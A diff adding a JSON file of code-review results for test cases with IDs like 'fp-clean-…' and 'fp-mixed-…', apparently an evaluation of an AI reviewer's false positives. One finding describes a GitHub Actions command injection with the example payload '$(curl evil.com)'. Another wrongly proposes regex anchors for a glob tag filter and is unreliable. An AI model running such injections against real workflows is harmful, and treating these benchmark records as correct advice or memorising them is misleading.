@@ -1,0 +1,164 @@
+{
+ "fp-clean-address-split-cleanup": null,
+ "fp-clean-celery-email-batch": null,
+ "fp-clean-cli-backup-pruner": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "fp-clean-csv-import-fastapi": null,
+ "fp-clean-gha-pr-preview": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "fp-clean-gha-terraform-plan": null,
+ "fp-clean-notification-retry": null,
+ "fp-clean-npm-release-workflow": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": ".github/workflows/release.yml\n",
+    "issue_header": "Unanchored tag pattern\n",
+    "issue_content": "The tag filter `v[0-9]+.[0-9]+.[0-9]+` is not anchored, so the workflow also triggers for tags that merely contain a version-like substring, e.g. `v1.2.3-rc.1` or `xv1.2.3`. The `verify` step rejects these, but each such tag still spins up a full workflow run (checkout, npm ci, tests, build) that is guaranteed to fail. Anchoring the pattern with `^` and `$` limits the trigger to exact `vX.Y.Z` tags.\n",
+    "start_line": 5,
+    "end_line": 5,
+    "existing_code": "      tags: ['v[0-9]+.[0-9]+.[0-9]+']\n",
+    "improved_code": "      tags: ['^v[0-9]+\\.[0-9]+\\.[0-9]+$']\n"
+   },
+   {
+    "relevant_file": ".github/workflows/release.yml\n",
+    "issue_header": "Short registry wait\n",
+    "issue_content": "The \"Wait until the version is visible\" step uses `curl --retry 5 --retry-delay 5`, which gives up after roughly 25 seconds. npm registry propagation commonly takes several minutes, so the publish job can fail even though `npm publish` succeeded, leaving the package published but the GitHub release uncreated. A loop that polls for a longer window (e.g. 6 minutes) before failing would avoid this false-negative.\n",
+    "start_line": 56,
+    "end_line": 61,
+    "existing_code": "  - name: Wait until the version is visible\n    env:\n      TAG: ${{ github.ref_name }}\nrun: |2\n  version=\"${TAG#v}\"\n  curl -fsS --retry 5 --retry-delay 5 --retry-all-errors -o /dev/null \"https://registry.npmjs.org/acme-widgets/${version}\"\n",
+    "improved_code": "  - name: Wait until the version is visible\n    env:\n      TAG: ${{ github.ref_name }}\nrun: |2\n  version=\"${TAG#v}\"\n  for _ in $(seq 1 12); do\n    if curl -fsS -o /dev/null \"https://registry.npmjs.org/acme-widgets/${version}\"; then\n      exit 0\n    fi\n    sleep 30\n  done\n  echo \"version ${version} not visible on npm after 6 minutes\" >&2\n  exit 1\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "fp-clean-pdf-invoice-render": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "billing/tasks.py\n",
+    "issue_header": "Retry Gap\n",
+    "issue_content": "The `render_invoice_pdf` task declares `max_retries=3` but only catches `render.RenderError`. If `repository.get_invoice` or `repository.list_lines` raises a transient database error (e.g. a brief connection blip), the exception propagates unhandled and the task fails permanently without retrying, even though the retry configuration suggests transient failures should be retried.\n",
+    "start_line": 37,
+    "end_line": 46,
+    "existing_code": "invoice = repository.get_invoice(invoice_id)\nif invoice is None:\n    log.warning(\"invoice %s vanished before its PDF was rendered\", invoice_id)\n    return None\nlines = repository.list_lines(invoice_id)\ntry:\n    path = render.write_invoice_pdf(invoice_id, invoice, lines, render.archive_root())\nexcept render.RenderError as error:\n    log.warning(\"rendering invoice %s failed: %s\", invoice_id, error)\n    raise self.retry(exc=error)\n",
+    "improved_code": "try:\n    invoice = repository.get_invoice(invoice_id)\n    if invoice is None:\n        log.warning(\"invoice %s vanished before its PDF was rendered\", invoice_id)\n        return None\n    lines = repository.list_lines(invoice_id)\n    path = render.write_invoice_pdf(invoice_id, invoice, lines, render.archive_root())\nexcept render.RenderError as error:\n    log.warning(\"rendering invoice %s failed: %s\", invoice_id, error)\n    raise self.retry(exc=error)\nexcept Exception as error:\n    log.warning(\"rendering invoice %s failed: %s\", invoice_id, error)\n    raise self.retry(exc=error)\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "fp-clean-py-backfill-migration": null,
+ "fp-clean-py-http-retry-client": null,
+ "fp-clean-rate-limiter-middleware": null,
+ "fp-clean-rn-offline-queue": null,
+ "fp-clean-search-reindex-scheduler": null,
+ "fp-clean-session-verify": null,
+ "fp-clean-settings-loader": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "fp-clean-sh-cert-renew-hook": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "fp-clean-sh-docker-prune": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "scripts/docker/prune-images.sh\n",
+    "issue_header": "Error message lost\n",
+    "issue_content": "On line 71, `${output##*$'\\n'}` is intended to extract the last line of Docker's error output, but because Docker's error message ends with a newline, the `##` (longest prefix) match consumes the entire string, leaving an empty result. The log line becomes `docker refused to remove <ref>, kept: ` with no reason. This affects any manual run where an operator needs to understand why a removal was refused; in the cron context the stdout is discarded so the impact is limited, but the diagnostic information is still lost.\n",
+    "start_line": 71,
+    "end_line": 71,
+    "existing_code": "log \"docker refused to remove $ref, kept: ${output##*$'\\n'}\"\n",
+    "improved_code": "log \"docker refused to remove $ref, kept: ${output%$'\\n'}\"\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "fp-clean-sh-log-rotate": null,
+ "fp-clean-sql-matview-refresh": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "fp-clean-sql-partition-maintenance": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "fp-clean-sqlalchemy-report-filters": null,
+ "fp-clean-stock-reservation": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "fp-clean-ts-ws-presence": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "fp-clean-vue-form-wizard": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "fp-clean-vue-infinite-list": null,
+ "fp-clean-vue-note-preview": null,
+ "fp-clean-webhook-dispatcher": null,
+ "fp-mixed-gha-issue-triage": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": ".github/workflows/issue-triage.yml\n",
+    "issue_header": "Command Injection\n",
+    "issue_content": "The issue title is interpolated directly into a shell assignment (`title=\"${{ github.event.issue.title }}\"`). GitHub Actions substitutes the expression as raw text before the shell parses the line, so a title containing `$(...)` will be executed as a command in the workflow step (e.g. a title of `$(curl evil.com)` runs that command with the workflow's `contents: read` / `issues: write` permissions). A title containing `$VAR` or `${VAR}` will also expand the variable. The title should be passed through an `env:` entry (e.g. `ISSUE_TITLE: ${{ github.event.issue.title }}`) and referenced as `\"$ISSUE_TITLE\"` in the `run:` block, which performs only simple variable expansion with no command substitution.\n",
+    "start_line": 36,
+    "end_line": 36,
+    "existing_code": "title=\"${{ github.event.issue.title }}\"\n",
+    "improved_code": "title=\"$ISSUE_TITLE\"\n"
+   }
+  ],
+  "security_concerns": "Command injection: The issue title is interpolated directly into a shell assignment in the `run:` block (line 36). Because the expression output is substituted as raw text before the shell parses the line, a title containing `$(malicious_command)` will execute that command with the workflow's permissions (`contents: read`, `issues: write`). A title containing `$ENV_VAR` or `${ENV_VAR}` will also expand the variable. The fix is to pass the title through an `env:` entry and reference it as a plain variable in the `run:` block.\n"
+ },
+ "fp-mixed-password-reset": null,
+ "fp-mixed-report-recipients": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "reports/tasks.py\n",
+    "issue_header": "Mutable Default Argument\n",
+    "issue_content": "`collect_recipients` uses a mutable default argument (`recipients: list[str] = []`). In `send_monthly_reports` it is called inside a loop over tenants without passing the third argument, so every call reuses the same list object. After the first tenant's subscribers are appended, the second tenant's recipient list already contains the first tenant's addresses, causing cross-tenant email leakage. For example, with two tenants, tenant 2's report would be sent to tenant 1's subscribers as well.\n",
+    "start_line": 31,
+    "end_line": 36,
+    "existing_code": "def collect_recipients(session: Session, tenant_id: int, recipients: list[str] = []) -> list[str]:\n    \"\"\"The tenant's active subscribers, after any addresses the caller passes in, without duplicates.\"\"\"\n    for email in subscriber_emails(session, tenant_id):\n        if email.lower() not in {known.lower() for known in recipients}:\n            recipients.append(email)\n    return recipients\n",
+    "improved_code": "def collect_recipients(session: Session, tenant_id: int, recipients: list[str] | None = None) -> list[str]:\n    \"\"\"The tenant's active subscribers, after any addresses the caller passes in, without duplicates.\"\"\"\n    if recipients is None:\n        recipients = []\n    for email in subscriber_emails(session, tenant_id):\n        if email.lower() not in {known.lower() for known in recipients}:\n            recipients.append(email)\n    return recipients\n"
+   }
+  ],
+  "security_concerns": "Plain SMTP connection: `send_mail` connects to the SMTP server on port 25 without STARTTLS or TLS. In a production environment this transmits email content (including tenant financial figures) in cleartext over the network. If the SMTP relay is on an untrusted network, an attacker could intercept or tamper with the report emails. Consider using `smtplib.SMTP(..., context=ssl.create_default_context())` with STARTTLS, or connecting over an explicit TLS port (e.g. 465).\n"
+ },
+ "fp-mixed-sh-release-prune": null,
+ "fp-mixed-ts-tenant-slug": null
+}
